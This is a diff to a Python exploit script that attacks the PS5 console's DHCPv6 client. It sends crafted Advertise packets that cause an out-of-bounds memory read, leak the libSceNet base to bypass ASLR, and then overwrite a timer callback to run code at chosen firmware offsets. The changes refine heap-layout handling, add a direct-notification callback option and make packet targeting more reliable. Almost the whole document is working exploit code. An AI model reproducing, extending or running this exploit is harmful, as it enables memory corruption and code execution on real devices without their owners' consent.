@@ -108,6 +108,16 @@ def extract_iaid(ia_na):
     return ia_na[:4] if ia_na and len(ia_na) >= 4 else b'\x00\x00\x00\x01'
 
 
+def peer_matches(cid, peer_mac):
+    """True if the ClientID carries the PS5's MAC. ClientID = 2-byte hw
+    type + link-layer address; the PS5 (hwtype 0x0003) puts its MAC at
+    offset 4. A LAN DHCPv6 solicitor (DUID-LL layout) does not match."""
+    if not peer_mac:
+        return True
+    want = bytes.fromhex(peer_mac.replace(':', '').replace('-', ''))
+    return cid[4:4 + len(want)] == want
+
+
 # ─── Platform Abstraction ────────────────────────────────────────
 
 _ifindex = None
@@ -462,10 +472,18 @@ def ping_alive(ip, timeout=2):
                 ['ping', '-n', '1', '-w', str(timeout * 1000), ip],
                 capture_output=True, timeout=timeout + 2)
         else:
-            r = subprocess.run(
-                ['ping', '-c', '1', '-W', str(timeout), ip],
-                capture_output=True, timeout=timeout + 1)
-        return r.returncode == 0
+            # Minimal containers (forge-toolbox) may lack iputils ping but
+            # include busybox ping; try both.
+            for cmd in (['ping', '-c', '1', '-W', str(timeout), ip],
+                        ['busybox', 'ping', '-c', '1', '-W', str(timeout), ip]):
+                try:
+                    r = subprocess.run(cmd, capture_output=True,
+                                       timeout=timeout + 1)
+                    if r.returncode == 0:
+                        return True
+                except FileNotFoundError:
+                    continue
+            return False
     except Exception:
         return False
 
@@ -480,17 +498,23 @@ def load_offsets(fw_version):
     return FIRMWARE_OFFSETS[fw_version]
 
 
-def craft_oob_advertise(txid, cid, iaid):
+def craft_oob_advertise(txid, cid, iaid, preference=None):
     cid_opt = dhcp6_option(OPT_CLIENTID, cid)
     sid_opt = dhcp6_option(OPT_SERVERID, server_duid())
-    non_pad = 4 + len(cid_opt) + len(sid_opt) + 4 + 4 + 8 + 4 + 4 + 8
+    # Optional DHCPv6 Preference option (code 7). Placed before IA_NA and the
+    # IA_NA padding reduced by its size so total packet length stays 2044 and
+    # the OOB read at the end is byte-for-byte unchanged.
+    pref_opt = (dhcp6_option(7, bytes([preference & 0xff]))
+                if preference is not None else b'')
+    non_pad = 4 + len(cid_opt) + len(sid_opt) + len(pref_opt) + 4 + 4 + 8 + 4 + 4 + 8
     pad_data = max(2044 - non_pad, 0)
     ia_data = iaid + struct.pack('>II', 3600, 5400)
-    ia_data += struct.pack('>HH', 0xFFFF, pad_data) + b'\x00' * pad_data
+    ia_data += struct.pack('>HH', 0xFFFF, pad_data) + bytes(range(256)) * (pad_data // 256) + bytes(range(pad_data % 256))
     ia_data += struct.pack('>HH', OPT_IA_ADDR, 24)
-    ia_data += b'\x20\x01\x0d\xb8\x00\x00\x00\x00'
+    ia_data += b'\x20\x01\x0d\xb8\x9f\x9f\x41\xff'
     return dhcp6_msg(DHCP6_ADVERTISE, txid,
-                     cid_opt + sid_opt + dhcp6_option(OPT_IA_NA, ia_data))
+                     cid_opt + sid_opt + pref_opt +
+                     dhcp6_option(OPT_IA_NA, ia_data))
 
 def craft_short_reply(txid, cid, iaid, lifetime=3):
     ia_data = iaid + struct.pack('>II', 1, 2)
@@ -564,6 +588,20 @@ def derive_N(addr, pref, valid, fw):
                f'  (buf_hdr=0x{buf_hdr:x})')
         return N, buf_hdr
 
+    # Fallback for auto-IP/DHCPv4 pool shifts (14.00 native-GPU chain): the
+    # whole pool moves within the boot by pool_shift while N stays
+    # n_align-aligned. Report the effective header offset so callers keep
+    # actual_buf_hdr + 0x28 == buf_recv + pool_shift.
+    raw_N = bk - std_hdr
+    pool_shift = raw_N % align
+    cand = raw_N - pool_shift
+    if n_lo <= cand <= n_hi:
+        fd_off = fd - cand
+        if ps + pool_shift <= fd_off <= pe + pool_shift:
+            vprint(f'  [LEAK] VALID: N=0x{cand:x}  pool_shift=0x{pool_shift:x}  '
+                   f'fd_off=0x{fd_off:x}')
+            return cand, std_hdr + pool_shift
+
     vprint(f'  [LEAK] REJECT: no candidate produced valid N '
            f'(bk=0x{bk:x} fd=0x{fd:x})')
     return None, 0
@@ -571,11 +609,13 @@ def derive_N(addr, pref, valid, fw):
 
 # ─── Exchange 2: Code Execution ───────────────────────────────────
 
-def craft_exploit(N, actual_buf_hdr, txid, cid, iaid, message, fw):
+def craft_exploit(N, actual_buf_hdr, txid, cid, iaid, message, fw,
+                  pool_shift=0, direct_notif=False):
     TMR6 = N + fw['timer_mgr']
-    BUF  = N + actual_buf_hdr + 0x28
+    BUF  = N + actual_buf_hdr + 0x28 + pool_shift
     DISP = N + fw['dispatcher']
     FUNC = N + fw['sendnotif']
+    TIMER_CB = FUNC if direct_notif else DISP
     STRUCT_PTR = BUF + DS_OFF
 
     opt_cid = dhcp6_option(OPT_CLIENTID, cid)
@@ -619,7 +659,7 @@ def craft_exploit(N, actual_buf_hdr, txid, cid, iaid, message, fw):
     timer1 = bytearray(48)
     struct.pack_into('<Q', timer1, 8, NT)
     struct.pack_into('<Q', timer1, 16, 0)
-    struct.pack_into('<Q', timer1, 24, DISP)
+    struct.pack_into('<Q', timer1, 24, TIMER_CB)
     struct.pack_into('<Q', timer1, 32, STRUCT_PTR)
 
     null_tmr = bytearray(48)
@@ -645,7 +685,10 @@ def craft_exploit(N, actual_buf_hdr, txid, cid, iaid, message, fw):
 
     base_opts = std_opts + opt_pad + opt_chunk + opt_t1 + opt_nt + dns_opts
     base_len = 4 + len(base_opts)
-    target_len = DS_OFF + 0x210 + 8
+    # Cover FreeChunk's backward-coalesce read at BUF+0x710.  Without this,
+    # stale bytes in buf_recv (e.g. non-zero OOB padding) cause a bad coalesce
+    # and crash the DHCPv6/timer thread before the notification fires.
+    target_len = max(DS_OFF + 0x210 + 8, 0x718)
     ext_needed = target_len - base_len
     opt_ext = dhcp6_option(0x7FF1, b'\x00' * (ext_needed - 4)) \
               if ext_needed > 4 else b''
@@ -697,6 +740,9 @@ def main():
                              'Prints raw leaked bytes without needing valid '
                              'firmware offsets. Use to test if a new firmware '
                              'is vulnerable to the OOB read.')
+    parser.add_argument('--direct-notif', action='store_true',
+                        help='Call sendnotif directly as the timer callback '
+                             'instead of routing through dispatcher.')
     args = parser.parse_args()
 
     global VERBOSE
@@ -797,6 +843,10 @@ def main():
             continue
 
         print(f'[+] ASLR bypass: libSceNet base = 0x{N:x}')
+        buf_delta = actual_buf_hdr - fw['buf_hdr']
+        if buf_delta:
+            print(f'[+] receive-slot/pool buf delta = {buf_delta:+#x} — '
+                  f'runtime BUF = 0x{N + actual_buf_hdr + 0x28:x}')
         reply_pkt = craft_short_reply(rt, ro.get(OPT_CLIENTID, b''),
                  extract_iaid(ro.get(OPT_IA_NA, b'')), lifetime=2)
         vprint(f'  [SEND] Short Reply ({len(reply_pkt)}B, lifetime=2s) to {rs}')
@@ -835,11 +885,15 @@ def main():
         iaid = extract_iaid(opts.get(OPT_IA_NA, b''))
         print(f'[+] Got Solicit from {src}')
 
-        pkt = craft_exploit(N, actual_buf_hdr, txid, cid, iaid, args.message, fw)
+        pkt = craft_exploit(N, actual_buf_hdr, txid, cid, iaid,
+                            args.message, fw,
+                            direct_notif=args.direct_notif)
+        cb_label = ('sendnotif(direct)' if args.direct_notif else
+                    f'dispatcher=N+0x{fw["dispatcher"]:x}')
         vprint(f'  [SEND] Exploit Advertise ({len(pkt)}B) to {src}')
         vprint(f'  [SEND] Payload targets: timer_mgr=N+0x{fw["timer_mgr"]:x}, '
-               f'dispatcher=N+0x{fw["dispatcher"]:x}, '
-               f'sendnotif=N+0x{fw["sendnotif"]:x}')
+               f'{cb_label}, sendnotif=N+0x{fw["sendnotif"]:x}, '
+               f'BUF=N+0x{actual_buf_hdr + 0x28:x}')
         send_pkt(sock, pkt, src, ifidx)
         print(f'[*] Exploit sent ({len(pkt)} bytes)')
 
